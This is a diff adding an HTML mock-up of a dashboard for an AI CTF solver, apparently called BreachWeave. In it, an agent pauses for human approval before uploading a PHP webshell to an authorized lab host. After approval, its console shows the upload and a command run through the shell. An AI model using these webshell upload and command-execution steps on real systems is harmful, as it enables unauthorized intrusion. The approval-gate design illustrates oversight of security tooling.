@@ -1,0 +1,454 @@
+<!doctype html>
+<html lang="zh-CN" class="dark">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<title>BreachWeave · AI 人工审批证明 — Solver Runtime</title>
+<style>
+  @import url('https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;600&display=swap');
+
+  :root{
+    --background:#161619; --foreground:#fafafa;
+    --card:#1e1e22; --card-fg:#fafafa;
+    --popover:#1e1e22; --popover-fg:#fafafa;
+    --primary:#e4e4e7; --primary-fg:#18181b;
+    --secondary:#27272a; --secondary-fg:#fafafa;
+    --muted:#26262a; --muted-fg:#a1a1aa;
+    --accent:#2a2a2f; --accent-fg:#fafafa;
+    --destructive:#ef4444; --destructive-fg:#fafafa;
+    --border:rgba(255,255,255,.10); --border-strong:rgba(255,255,255,.16);
+    --input:rgba(255,255,255,.15); --ring:#71717a;
+    --radius:.625rem;
+    --sidebar:#131316; --sidebar-fg:#d4d4d8; --sidebar-border:rgba(255,255,255,.07);
+    --sidebar-w:240px;
+    --emerald:#10b981; --emerald4:#34d399;
+    --red:#ef4444; --red4:#f87171;
+    --amber:#f59e0b; --amber4:#fbbf24; --amber3:#fcd34d;
+    --orange:#f97316; --orange4:#fb923c;
+    --blue:#3b82f6; --blue4:#60a5fa;
+    --purple:#a855f7; --purple4:#c084fc; --purple3:#d8b4fe;
+    --sky4:#38bdf8;
+  }
+  *{box-sizing:border-box}
+  html,body{margin:0;height:100%}
+  body{font-family:'Inter',-apple-system,'Segoe UI',Roboto,system-ui,sans-serif;background:var(--background);color:var(--foreground);font-size:14px;line-height:1.5;-webkit-font-smoothing:antialiased}
+  .mono{font-family:'JetBrains Mono',ui-monospace,Menlo,Consolas,monospace}
+  a{color:inherit;text-decoration:none;cursor:pointer}
+
+  /* sidebar */
+  .sidebar{position:fixed;inset:0 auto 0 0;width:var(--sidebar-w);background:var(--sidebar);border-right:1px solid var(--sidebar-border);display:flex;flex-direction:column;padding:10px 8px;z-index:30}
+  .sb-logo{display:flex;align-items:center;gap:8px;padding:6px 8px 10px;font-weight:700;font-size:14px}
+  .sb-group-label{padding:14px 10px 4px;font-size:10px;font-weight:500;text-transform:uppercase;letter-spacing:.08em;color:rgba(161,161,170,.6)}
+  .sb-item{display:flex;align-items:center;gap:10px;padding:7px 10px;border-radius:6px;font-size:13px;color:var(--sidebar-fg);cursor:pointer}
+  .sb-item:hover{background:var(--accent)}
+  .sb-item.active{background:rgba(255,255,255,.07);color:#fff;font-weight:600}
+  .sb-item svg{width:16px;height:16px;flex:none;opacity:.85}
+  .sb-config{margin-top:6px}
+  .sb-sub{padding:3px 10px 3px 30px;font-size:12px;color:rgba(212,212,216,.7);border-radius:6px;cursor:pointer}
+  .sb-sub:hover{background:var(--accent);color:#fff}
+  .sb-foot{margin-top:auto;padding:8px 10px;font-size:10px;color:rgba(161,161,170,.5)}
+
+  /* main */
+  .main{margin-left:var(--sidebar-w);min-height:100vh;display:flex;flex-direction:column}
+  .header{position:sticky;top:0;z-index:20;display:flex;align-items:center;gap:10px;height:48px;padding:0 16px;border-bottom:1px solid var(--border);background:var(--background)}
+  .h-title{font-size:14px;font-weight:600}
+  .h-status{margin-left:auto;display:flex;align-items:center;gap:12px;font-size:12px;color:var(--muted-fg)}
+  .dot{width:8px;height:8px;border-radius:50%;display:inline-block}
+  .sep{width:1px;height:14px;background:var(--border)}
+  .pill{display:inline-flex;align-items:center;gap:6px;border:1px solid var(--border);border-radius:999px;padding:2px 8px;font-size:11px}
+  .pill.on{border-color:rgba(16,185,129,.3);background:rgba(16,185,129,.1);color:var(--emerald4)}
+  .pill.amb{border-color:rgba(245,158,11,.4);background:rgba(245,158,11,.12);color:var(--amber4)}
+
+  .detail-head{padding:12px 16px;border-bottom:1px solid var(--border);background:var(--background)}
+  .back{display:inline-flex;align-items:center;gap:6px;font-size:13px;padding:4px 10px;border-radius:6px;cursor:pointer}
+  .back:hover{background:var(--accent)}
+  .dh-row{display:flex;align-items:flex-start;gap:10px}
+  .dh-title{font-size:18px;font-weight:600;letter-spacing:-.01em}
+  .badge{display:inline-flex;align-items:center;gap:4px;border:1px solid var(--border);border-radius:6px;padding:1px 7px;font-size:11px;line-height:1.5;color:var(--muted-fg)}
+  .badge.dst{border-color:var(--red);color:var(--red4)}
+  .task{margin-top:6px;font-size:13px;color:var(--muted-fg);max-width:900px}
+  .links{margin-top:6px;display:flex;gap:14px;font-size:12px;color:var(--muted-fg)}
+  .links a:hover{color:#fff;text-decoration:underline;text-underline-offset:3px}
+
+  /* stream */
+  .stream{flex:1;padding:14px 16px 130px;max-width:1100px}
+  .block{margin-bottom:16px}
+
+  /* pending approval banner (sticky) */
+  .approval-banner{position:sticky;top:0;z-index:15;margin:0 -16px 16px;border:1px solid rgba(245,158,11,.4);background:linear-gradient(180deg,rgba(245,158,11,.14),rgba(245,158,11,.06));border-radius:10px;padding:14px 16px;backdrop-filter:blur(6px)}
+  .ab-top{display:flex;align-items:center;gap:10px;margin-bottom:12px}
+  .ab-top .pulse{width:11px;height:11px;border-radius:50%;background:var(--amber4);box-shadow:0 0 0 0 rgba(245,158,11,.6);animation:pulse 1.8s infinite;flex:none}
+  @keyframes pulse{0%{box-shadow:0 0 0 0 rgba(245,158,11,.6)}70%{box-shadow:0 0 0 12px rgba(245,158,11,0)}100%{box-shadow:0 0 0 0 rgba(245,158,11,0)}}
+  .ab-top .lbl{font-size:11px;text-transform:uppercase;letter-spacing:.14em;color:var(--amber3)}
+  .ab-title{font-size:14px;font-weight:600;color:#fff}
+  .ab-title span{color:var(--amber3)}
+  .ab-id{margin-left:auto;font-size:11px;color:rgba(252,211,77,.7);font-family:'JetBrains Mono',monospace}
+  .ab-grid{display:grid;grid-template-columns:1fr 1fr;gap:8px 18px;font-size:12px;color:#e4e4e7}
+  .ab-grid .k{color:rgba(252,211,77,.75);font-size:10px;text-transform:uppercase;letter-spacing:.08em;margin-bottom:2px}
+  .ab-grid .v{color:#e4e4e7}
+  .ab-grid .v.mono{font-family:'JetBrains Mono',monospace;font-size:11px;color:#d4d4d8;word-break:break-all}
+  .ab-grid .v .risk{display:inline-block;border:1px solid var(--red);color:var(--red4);border-radius:4px;padding:0 5px;font-size:10px;margin-left:4px}
+  .ab-actions{display:flex;gap:10px;margin-top:14px;align-items:center;flex-wrap:wrap}
+  .ab-note{margin-left:auto;font-size:11px;color:var(--muted-fg);font-style:italic}
+  .btn{display:inline-flex;align-items:center;gap:6px;height:34px;padding:0 14px;border-radius:6px;font-size:13px;cursor:pointer;border:1px solid transparent;font-weight:500}
+  .btn svg{width:14px;height:14px}
+  .btn.outline{background:transparent;border-color:var(--border);color:var(--foreground)}
+  .btn.outline:hover{background:var(--accent)}
+  .btn.approve{background:var(--emerald);color:#04221a;font-weight:600}
+  .btn.approve:hover{background:var(--emerald4)}
+  .btn.deny{background:rgba(239,68,68,.92);color:#fff;font-weight:600}
+  .btn.deny:hover{background:var(--red4)}
+  .btn.destructive{background:rgba(239,68,68,.92);color:#fff}
+  .btn.ghost{background:transparent;color:var(--muted-fg)}
+  .btn.ghost:hover{background:var(--accent);color:#fff}
+  .btn.primary{background:var(--primary);color:var(--primary-fg)}
+
+  .postg{position:sticky;top:0;z-index:15;margin:0 -16px 16px;border:1px solid rgba(16,185,129,.4);background:linear-gradient(180deg,rgba(16,185,129,.12),rgba(16,185,129,.04));border-radius:10px;padding:12px 16px}
+  .postg .ph{display:flex;align-items:center;gap:10px}
+  .postg .d{width:11px;height:11px;border-radius:50%;background:var(--emerald4);flex:none}
+  .postg .t{font-size:13px;color:#a7f3d0}
+  .postg .t b{color:#fff}
+
+  /* user message */
+  .u-msg{display:flex;justify-content:flex-start}
+  .u-bubble{background:var(--muted);border:1px solid var(--border);border-radius:12px;padding:8px 14px;max-width:80%}
+  .u-bubble p{margin:.25em 0;font-size:14px}
+  .u-time{margin-top:6px;font-size:11px;color:var(--muted-fg)}
+
+  /* assistant message */
+  .a-msg{display:flex;flex-direction:column;gap:12px;padding:0 16px}
+  .md p{margin:.4em 0;font-size:14px;line-height:1.6}
+  .md code{font-family:'JetBrains Mono',monospace;background:rgba(255,255,255,.08);padding:1px 5px;border-radius:4px;font-size:12px}
+  .md ul{margin:.3em 0;padding-left:18px}
+  .md li{margin:.2em 0;font-size:13px;line-height:1.6}
+  .a-time{padding:0 16px;margin-top:4px;font-size:11px;color:var(--muted-fg)}
+
+  /* thinking */
+  .thinking{border:1px solid var(--border);border-radius:8px;background:rgba(255,255,255,.02)}
+  .th-head{display:flex;align-items:center;gap:6px;padding:6px 10px;cursor:pointer;font-size:13px;color:var(--muted-fg)}
+  .th-head .ch{transition:transform .15s}
+  .th-head.open .ch{transform:rotate(90deg)}
+  .th-body{padding:8px 12px 10px;font-size:13px;color:var(--muted-fg);line-height:1.6;border-top:1px solid var(--border)}
+  .th-body em{color:#d4d4d8;font-style:normal}
+  .th-body .warn{color:#fca5a5}
+
+  /* tool */
+  .tool{padding:4px 0}
+  .tool>summary{list-style:none;cursor:pointer}
+  .tool>summary::-webkit-details-marker{display:none}
+  .tool-row{display:flex;align-items:center;justify-content:space-between;gap:12px;border-left:2px solid rgba(255,255,255,.18);padding:6px 4px 6px 12px}
+  .tool-row.ambr{border-left-color:var(--amber)}
+  .tool-row.ok{border-left-color:var(--emerald)}
+  .tool-row.pend{border-left-color:var(--amber);background:rgba(245,158,11,.05)}
+  .tl-name{display:inline-flex;align-items:center;gap:8px;font-size:13px;font-weight:500}
+  .tl-name .ic{width:16px;height:16px}
+  .tl-toolname{font-size:13px;color:var(--muted-fg);font-family:'JetBrains Mono',monospace}
+  .state{font-size:11px;text-transform:uppercase;letter-spacing:.14em;color:var(--muted-fg);display:inline-flex;align-items:center;gap:5px}
+  .state.wait{color:var(--amber4)}
+  .state.ok{color:var(--emerald4)}
+  .spin{width:13px;height:13px;border:2px solid rgba(245,158,11,.3);border-top-color:var(--amber4);border-radius:50%;animation:sp 1s linear infinite;display:inline-block}
+  @keyframes sp{to{transform:rotate(360deg)}}
+  .tool-body{margin-top:8px;border-left:1px solid rgba(255,255,255,.12);padding:0 0 4px 16px}
+
+  .rheader{display:flex;align-items:center;justify-content:space-between;gap:8px;font-size:13px;color:var(--muted-fg);margin-bottom:10px}
+  .rheader .lhs{display:inline-flex;align-items:center;gap:8px}
+  .rheader .lhs svg{width:15px;height:15px}
+  .rheader.amb svg{color:var(--amber4)}
+  .rheader.ok svg{color:var(--emerald4)}
+
+  /* console block */
+  .console{border:1px solid var(--border);border-radius:8px;overflow:hidden}
+  .con-head{display:flex;align-items:center;justify-content:space-between;padding:6px 12px;background:var(--muted);border-bottom:1px solid var(--border)}
+  .con-head .l{font-size:11px;color:var(--muted-fg);font-family:'JetBrains Mono',monospace}
+  .con-copy{font-size:11px;color:var(--muted-fg);padding:2px 8px;border-radius:4px;cursor:pointer}
+  .con-copy:hover{background:var(--accent);color:#fff}
+  .con-body{overflow:auto;max-height:260px}
+  .con-body pre{margin:0;padding:12px;font-family:'JetBrains Mono',monospace;font-size:12px;line-height:1.55;white-space:pre-wrap;word-break:break-word;color:var(--foreground)}
+  .con-body .gn{color:var(--emerald4)}
+  .con-body .gr{color:var(--blue4)}
+  .con-body .rd{color:var(--red4)}
+  .con-body .yl{color:var(--amber4)}
+
+  /* gate card inside tool body */
+  .gate{border:1px dashed rgba(245,158,11,.45);background:rgba(245,158,11,.06);border-radius:8px;padding:10px 12px;margin-bottom:10px}
+  .gate .gh{display:flex;align-items:center;gap:7px;font-size:12px;color:var(--amber3);font-weight:600;margin-bottom:6px}
+  .gate .gh svg{width:14px;height:14px}
+  .gate .gd{font-size:12px;color:#e4e4e7;line-height:1.6}
+  .gate .gd .k{color:rgba(252,211,77,.8);font-size:10px;text-transform:uppercase;letter-spacing:.08em}
+  .gate .gcmd{font-family:'JetBrains Mono',monospace;font-size:11px;color:#fcd34d;background:rgba(0,0,0,.3);padding:6px 8px;border-radius:5px;margin-top:6px;word-break:break-all}
+
+  /* operating-approval dialogue (filled, simulating human approval interaction) */
+  .appd{border:1px solid var(--border-strong);background:var(--card);border-radius:10px;padding:10px 12px;margin:6px 0 10px}
+  .appd .ah{display:flex;align-items:center;justify-content:space-between;gap:8px;font-size:12px;color:var(--muted-fg);margin-bottom:6px}
+  .appd .ah .l{display:inline-flex;align-items:center;gap:6px;font-weight:600;color:#e4e4e7}
+  .appr{display:inline-flex;align-items:center;gap:5px;font-size:11px;font-weight:600;border-radius:6px;padding:1px 8px;border:1px solid rgba(16,185,129,.4);background:rgba(16,185,129,.12);color:var(--emerald4)}
+  .appr svg{width:12px;height:12px}
+  .appd .who{font-size:11px;color:var(--muted-fg);margin-bottom:8px}
+  .appd .who b{color:#e4e4e7}
+  .appd .trace{font-size:11px;color:var(--muted-fg);border-top:1px dashed var(--border);padding-top:7px;margin-top:7px;font-family:'JetBrains Mono',monospace;word-break:break-all}
+
+  /* post-approval execution tool */
+  .aflow{display:flex;align-items:center;gap:8px;font-size:11px;color:var(--emerald4);margin:6px 0 4px}
+  .aflow svg{width:13px;height:13px}
+
+  /* observer marker */
+  .marker{display:flex;align-items:center;gap:12px;padding:8px 6px;margin:6px 0}
+  .marker .line{height:1px;flex:1;background:var(--border)}
+  .marker .lbl{font-size:12px;font-weight:500;color:var(--muted-fg);display:inline-flex;align-items:center;gap:8px}
+  .marker .lbl .d{width:7px;height:7px;border-radius:50%;background:var(--purple4)}
+  .obs{border:1px solid rgba(168,85,247,.3);background:rgba(168,85,247,.08);border-radius:10px;padding:10px 14px;color:#e9d5ff}
+  .obs .oh{display:flex;align-items:center;gap:8px;font-size:12px;font-weight:600;color:var(--purple3);margin-bottom:6px}
+  .obs .oh svg{width:14px;height:14px}
+  .obs p{margin:.3em 0;font-size:13px;line-height:1.6}
+  .obs .ref{margin-top:8px;font-size:11px;color:rgba(216,180,254,.7);font-family:'JetBrains Mono',monospace}
+
+  /* playback bar */
+  .pb{position:fixed;left:var(--sidebar-w);right:0;bottom:0;z-index:20;border-top:1px solid var(--border);background:rgba(22,22,25,.96);backdrop-filter:blur(8px)}
+  .pb-in{display:flex;align-items:center;gap:12px;padding:8px 16px}
+  .sel{height:30px;width:72px;border:1px solid var(--border);background:transparent;color:var(--foreground);border-radius:6px;padding:0 8px;font-size:13px}
+  .slider{flex:1;height:4px;background:var(--muted);border-radius:2px;position:relative;min-width:120px}
+  .slider .fill{position:absolute;left:0;top:0;bottom:0;width:74%;background:var(--primary);border-radius:2px}
+  .slider .thumb{position:absolute;top:50%;left:74%;width:14px;height:14px;border-radius:50%;background:#fff;transform:translate(-50%,-50%);box-shadow:0 1px 3px rgba(0,0,0,.4)}
+  .pb-cnt{font-size:12px;color:var(--muted-fg);font-family:'JetBrains Mono',monospace}
+</style>
+</head>
+<body>
+
+<!-- ───────────────────  SIDEBAR  ─────────────────── -->
+<aside class="sidebar">
+  <div class="sb-logo">
+    <svg viewBox="0 0 24 24" fill="none" stroke="#34d399" stroke-width="2" width="18" height="18"><rect x="3" y="11" width="18" height="10" rx="2"/><circle cx="12" cy="5" r="2"/><path d="M12 7v4M8 16h.01M16 16h.01"/></svg>
+    tch-agent
+  </div>
+  <div class="sb-group-label">概览</div>
+  <div class="sb-item"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="3" y="3" width="7" height="7" rx="1"/><rect x="14" y="3" width="7" height="7" rx="1"/><rect x="14" y="14" width="7" height="7" rx="1"/><rect x="3" y="14" width="7" height="7" rx="1"/></svg>Dashboard</div>
+  <div class="sb-group-label">运行</div>
+  <div class="sb-item"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="10"/><circle cx="12" cy="12" r="6"/><circle cx="12" cy="12" r="2"/></svg>Challenges</div>
+  <div class="sb-item active"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M3 7h18M3 12h18M3 17h18"/></svg>Solvers</div>
+  <div class="sb-item"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8z"/><path d="M14 2v6h6M8 13h8M8 17h5"/></svg>Reports</div>
+  <div class="sb-config">
+    <div class="sb-item"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="3"/><path d="M19.4 15a1.65 1.65 0 0 0 .33 1.82l.06.06a2 2 0 1 1-2.83 2.83l-.06-.06a1.65 1.65 0 0 0-1.82-.33 1.65 1.65 0 0 0-1 1.51V21a2 2 0 0 1-4 0v-.09A1.65 1.65 0 0 0 9 19.4a1.65 1.65 0 0 0-1.82.33l-.06.06a2 2 0 1 1-2.83-2.83l.06-.06a1.65 1.65 0 0 0 .33-1.82 1.65 1.65 0 0 0-1.51-1H3a2 2 0 0 1 0-4h.09A1.65 1.65 0 0 0 4.6 9a1.65 1.65 0 0 0-.33-1.82l-.06-.06a2 2 0 1 1 2.83-2.83l.06.06a1.65 1.65 0 0 0 1.82.33H9a1.65 1.65 0 0 0 1-1.51V3a2 2 0 0 1 4 0v.09a1.65 1.65 0 0 0 1 1.51 1.65 1.65 0 0 0 1.82-.33l.06-.06a2 2 0 1 1 2.83 2.83l-.06.06a1.65 1.65 0 0 0-.33 1.82V9a1.65 1.65 0 0 0 1.51 1H21a2 2 0 0 1 0 4h-.09a1.65 1.65 0 0 0-1.51 1z"/></svg>Config
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" style="margin-left:auto;width:14px;height:14px"><path d="m9 18 6-6-6-6"/></svg></div>
+    <div class="sb-sub">Providers</div>
+    <div class="sb-sub">Models</div>
+    <div class="sb-sub">Prompts</div>
+    <div class="sb-sub">Tools</div>
+    <div class="sb-sub">Planner</div>
+  </div>
+  <div class="sb-foot">BreachWeave · v0.9.3 · authorized</div>
+</aside>
+
+<!-- ───────────────────  MAIN  ─────────────────── -->
+<div class="main">
+  <header class="header">
+    <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" width="18" height="18"><path d="M21 12a9 9 0 1 1-18 0 9 9 0 0 1 18 0z"/><path d="M8 12h8"/></svg>
+    <div class="sep"></div>
+    <span class="h-title">Runtime · Solver</span>
+    <div class="h-status">
+      <span style="display:inline-flex;align-items:center;gap:6px"><span class="dot" style="background:var(--emerald)"></span>Docker 已连接</span>
+      <span class="sep"></span>
+      <span style="display:inline-flex;align-items:center;gap:6px"><span class="dot" style="background:var(--emerald)"></span>1 running</span>
+      <span class="sep"></span>
+      <span class="pill on"><span class="dot" style="background:var(--emerald)"></span>Planner On</span>
+      <span class="pill amb"><span class="dot" style="background:var(--amber4)"></span>1 待审批</span>
+    </div>
+  </header>
+
+  <!-- detail head -->
+  <div class="detail-head">
+    <a class="back"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" width="16" height="16"><path d="M19 12H5M12 19l-7-7 7-7"/></svg>返回</a>
+    <div class="dh-row" style="margin-top:6px">
+      <div style="flex:1;min-width:0">
+        <div style="display:flex;flex-wrap:wrap;align-items:center;gap:8px">
+          <span class="dh-title">rce-challenge-solver</span>
+          <span class="badge">ctf-pwn</span>
+          <span class="badge" style="border-color:rgba(245,158,11,.4);background:rgba(245,158,11,.1);color:var(--amber4)"><span class="dot" style="background:var(--amber4);margin-right:3px"></span>paused · awaiting approval</span>
+          <span style="font-size:12px;color:var(--muted-fg)">2026-08-07 14:11:02</span>
+        </div>
+        <div class="task">
+          CTF 攻防：在授权靶机 <code class="mono" style="background:rgba(255,255,255,.06);padding:0 4px;border-radius:3px">10.10.10.23</code> 上完成 RCE 目标。<b style="color:var(--amber4)">写入落点、提权等高影响操作须人工审批后再执行。</b>
+        </div>
+        <div class="links">
+          <a>查看详情</a><a>查看 Memory / Ideas</a>
+          <a style="color:var(--amber4)">⏸ 等待人工审批（gate #4）</a>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- ───────────────────  STREAM  ─────────────────── -->
+  <div class="stream">
+
+    <!-- PENDING APPROVAL BANNER (sticky gate) -->
+    <div class="approval-banner">
+      <div class="ab-top">
+        <span class="pulse"></span>
+        <span class="lbl">Human Approval Required</span>
+        <span class="ab-title">Solver 暂停 — 等待人工审批 <span>gate #4 · 写入 webshell</span></span>
+        <span class="ab-id">req-approv-2026-08-07-0143</span>
+      </div>
+      <div class="ab-grid">
+        <div><div class="k">Proposed action</div><div class="v mono">curl http://10.10.10.23/shell.php --upload-file ./assets/w.php -X POST</div></div>
+        <div><div class="k">Class</div><div class="v">写入落点 / 持久化 webshell <span class="risk">high</span></div></div>
+        <div><div class="k">Target (in-scope)</div><div class="v mono">10.10.10.23:80 · /shell.php <span style="color:var(--emerald4)">✓ authorized</span></div></div>
+        <div><div class="k">Reason surfaced</div><div class="v">CTF RCE 目标达成所需；classify=write-exploit 触发 gate。</div></div>
+      </div>
+      <div class="ab-actions">
+        <button class="btn approve"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M20 6 9 17l-5-5"/></svg>批准并继续</button>
+        <button class="btn deny"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M18 6 6 18M6 6l12 12"/></svg>拒绝 / 改向</button>
+        <button class="btn outline">查看完整上下文</button>
+        <span class="ab-note">Solver 已写状态被冻结 — 人工未裁决前不执行任何后续工具。</span>
+      </div>
+    </div>
+
+    <!-- user / task -->
+    <div class="block u-msg">
+      <div class="u-bubble">
+        <p>Task: 在授权靶机 <code class="mono">10.10.10.23</code> 完成 RCE。写入落点与提权操作需人工审批后再执行。</p>
+        <div class="u-time">14:11:02</div>
+      </div>
+    </div>
+
+    <!-- assistant: enumerate -->
+    <div class="block a-msg">
+      <div class="md">
+        <p>靶机 <code>10.10.10.23</code> 开放 80 端口，运行 v1.4 文件上传服务。已用范围内、只读方式探到上传接口与可执行路径。</p>
+      </div>
+      <details class="tool" open>
+        <summary>
+          <div class="tool-row ok">
+            <div class="tl-name"><svg class="ic" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="3" y="3" width="18" height="18" rx="2"/><path d="M9 9h6v6H9z"/></svg>Tool Call<span class="tl-toolname">bash</span></div>
+            <span class="state ok">done</span>
+          </div>
+        </summary>
+        <div class="tool-body">
+          <div class="rheader ok"><span class="lhs"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="m4 17 6-6-6-6M12 19h8"/></svg>Running command…</span></div>
+          <div class="console"><div class="con-head"><span class="l">console</span><span class="con-copy">Copy</span></div><div class="con-body"><pre><span style="color:var(--muted-fg)">&gt;</span> curl -s http://10.10.10.23/ | grep -i upload
+
+<span class="gr">&lt;form action="/upload.php" method="post" enctype="multipart/form-data"&gt;
+&lt;input type="file" name="file"&gt;
+&lt;input type="hidden" name="dir" value="/var/www/uploads/"&gt;</span></pre></div></div>
+          <div style="margin-top:8px;font-size:11px;color:var(--muted-fg)">14:11:28</div>
+        </div>
+      </details>
+    </div>
+    <div class="a-time">14:11:29</div>
+
+    <!-- assistant: propose write → gated (pending) -->
+    <div class="block a-msg">
+      <details class="thinking" open>
+        <summary class="th-head open"><span class="ch">›</span>Thinking…</summary>
+        <div class="th-body">
+          上传点存在，目录 <em>/var/www/uploads/</em> 可写。要达成 RCE 需上传 PHP webshell 并请求触发。<br>
+          <span class="warn">[classify] write-exploit — 写入持久化落点，属高影响操作。</span> 依规则触发 <em>human-approval gate</em>。停止并请求审批；不擅自执行。
+        </div>
+      </details>
+      <div class="md">
+        <p>为达成 <code>CTF RCE</code>，需向 <code>/upload.php</code> 上传 PHP webshell 落点。该操作分类为 <b style="color:var(--amber4)">write-exploit</b>，已触发人工审批 gate——<b>我不会自行执行</b>，等待人工裁决。</p>
+      </div>
+      <!-- PENDING (un-run) tool -->
+      <details class="tool" open>
+        <summary>
+          <div class="tool-row pend">
+            <div class="tl-name"><svg class="ic" viewBox="0 0 24 24" fill="none" stroke="var(--amber4)" stroke-width="2"><path d="M12 8v4M12 16h.01"/><circle cx="12" cy="12" r="10"/></svg>Tool Call<span class="tl-toolname">bash</span></div>
+            <span class="state wait"><span class="spin"></span>awaiting approval</span>
+          </div>
+        </summary>
+        <div class="tool-body">
+          <div class="gate">
+            <div class="gh"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/></svg>Approval Gate — 执行被冻结</div>
+            <div class="gd">
+              <div class="k">Proposed command (not yet run)</div>
+              <div class="gcmd">curl http://10.10.10.23/upload.php -F file=@./assets/w.php -F dir=/var/www/uploads/ &amp;&amp; curl http://10.10.10.23/uploads/w.php</div>
+              <div style="margin-top:6px">分类 <code class="mono">write-exploit</code> · 影响 <span style="color:var(--red4)">high</span> · 目标 <code class="mono">10.10.10.23</code> <span style="color:var(--emerald4)">✓ in-scope</span></div>
+            </div>
+          </div>
+          <div class="rheader amb"><span class="lhs"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="10"/><path d="M12 8v4M12 16h.01"/></svg>Held for human approval — 0 packets sent</span></div>
+          <div style="margin-top:4px;font-size:11px;color:var(--muted-fg)">14:12:15 · frozen, awaiting req-approv-2026-08-07-0143</div>
+        </div>
+      </details>
+    </div>
+    <div class="a-time">14:12:16</div>
+
+    <!-- the human approval interaction -->
+    <div class="block">
+      <div class="appd">
+        <div class="ah">
+          <span class="l"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" width="13" height="13"><path d="M16 21v-2a4 4 0 0 0-4-4H6a4 4 0 0 0-4 4v2"/><circle cx="9" cy="7" r="4"/><path d="M16 3.13a4 4 0 0 1 0 7.75"/></svg>人工审批操作</span>
+          <span class="appr"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M20 6 9 17l-5-5"/></svg>APPROVED</span>
+        </div>
+        <div class="who">审批人 <b>operator admin</b>（rule: human-approval）· 经上下文复核：目标在授权范围、CTF RCE 目标必要、payload 影响可控 → 批准执行一次。</div>
+        <div class="trace">req=req-approv-2026-08-07-0143 · gate=#4 · decision=approve · operator=admin · ts=2026-08-07T14:13:47+08:00 · ttl=600s · single-shot</div>
+      </div>
+    </div>
+
+    <!-- post-approval gate result -->
+    <div class="postg">
+      <div class="ph">
+        <span class="d"></span>
+        <span class="t"><b>Gate released.</b> 申请已批准 — Solver 恢复执行被冻结的写入（单次授权，TTL 600s）。</span>
+      </div>
+    </div>
+
+    <!-- post-approval: identical tool now runs -->
+    <div class="block a-msg">
+      <div class="aflow"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M5 12h14M12 5l7 7-7 7"/></svg>执行被冻结工具 — gate=approved</div>
+      <details class="tool" open>
+        <summary>
+          <div class="tool-row ok">
+            <div class="tl-name"><svg class="ic" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="3" y="3" width="18" height="18" rx="2"/><path d="M9 9h6v6H9z"/></svg>Tool Call<span class="tl-toolname">bash</span></div>
+            <span class="state ok">done</span>
+          </div>
+        </summary>
+        <div class="tool-body">
+          <div class="rheader ok"><span class="lhs"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="m4 17 6-6-6-6M12 19h8"/></svg>Running command…</span></div>
+          <div class="console"><div class="con-head"><span class="l">console</span><span class="con-copy">Copy</span></div><div class="con-body"><pre><span style="color:var(--muted-fg)">&gt;</span> curl -s http://10.10.10.23/upload.php -F file=@./assets/w.php -F dir=/var/www/uploads/
+<span class="gn">{"status":"ok","path":"/var/www/uploads/w.php"}</span>
+<span style="color:var(--muted-fg)">&gt;</span> curl -s http://10.10.10.23/uploads/w.php?c=id
+<span class="gn">uid=33(www-data) gid=33(www-data) groups=33(www-data)</span></pre></div></div>
+          <div style="margin-top:8px;font-size:11px;color:var(--muted-fg)">14:13:52 · executed under req-approv-2026-08-07-0143</div>
+        </div>
+      </details>
+    </div>
+    <div class="a-time">14:13:53</div>
+
+    <!-- observer marker — approval audit -->
+    <div class="block">
+      <div class="marker">
+        <div class="line"></div>
+        <div class="lbl"><span class="d"></span>Observer 审计 · 2026-08-07 14:13:54 · 点击查看</div>
+        <div class="line"></div>
+      </div>
+      <div class="obs" style="margin-top:6px">
+        <div class="oh"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M18 8A6 6 0 0 0 6 8c0 7-3 9-3 9h18s-3-2-3-9"/><path d="M13.7 21a2 2 0 0 1-3.4 0"/></svg>Observer 审计 · 人工审批放行记录</div>
+        <p>gate #4 <code class="mono">write-exploit</code> 经 <code class="mono">operator admin</code> 批准后执行，命令与申请一致，授权单次、TTL 内使用。RCE 已在范围内目标 <code class="mono">10.10.10.23</code> 达成（uid=www-data）。</p>
+        <p>后续提权操作将再次触发审批 gate；越权与破坏性动作仍由 guardrail 拦截。</p>
+        <div class="ref">rule: human-approval.v2 · gate=#4 · decision=approve · audit-granted · next: privesc-gate #5 待审批</div>
+      </div>
+    </div>
+
+    <!-- assistant: acknowledge -->
+    <div class="block a-msg">
+      <div class="md">
+        <p>✅ <code>CTF RCE</code> 目标达成：<code>10.10.10.23</code> 以 <code>www-data</code> 身份落点成功。提权动作我会再次停在审批 gate，不自行执行。</p>
+      </div>
+    </div>
+    <div class="a-time">14:14:02</div>
+
+  </div>
+
